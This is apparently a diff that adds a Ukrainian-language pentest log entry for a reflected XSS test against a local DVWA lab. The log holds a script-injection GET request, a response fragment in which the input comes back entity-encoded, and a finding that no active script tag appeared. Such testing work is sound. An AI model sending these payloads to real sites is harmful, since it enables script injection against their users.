@@ -1,0 +1,20 @@
+# В4. Відображений XSS (CWE-79) — /vulnerabilities/xss_r
+# Ціль: http://127.0.0.1:8080 (стенд Docker Compose, сервіс dvwa, Apache/www-data). Дані синтетичні.
+
+=== ЗАПИТ ===
+GET /vulnerabilities/xss_r/?name=<script>document.body.insertAdjacentHTML('afterbegin','<h1 id=xsspoc>XSS4 FIRED</h1>')</script>
+
+=== ВІДПОВІДЬ СЕРВЕРА (код 200), фрагмент ===
+pe="submit" value="Submit">
+			</p>
+
+		</form>
+		<pre>Hello &lt;script&gt;document.body.insertAdjacentHTML(&#039;afterbegin&#039;,&#039;&lt;h1 id=xsspoc&gt;XSS4 FIRED&lt;/h1&gt;&#039;)&lt;/script&gt;</pre>
+	</div>
+
+	<h2>More Information</h2>
+	<ul>
+		<li><a href="https://owasp.org/www-community/attacks/xss/" targe
+
+=== ОЗНАКА ЕКСПЛУАТАЦІЇ ===
+Активного тега <script> у відповіді немає (True); значення закодовано у сутності (&lt;script&gt; присутнє: True).
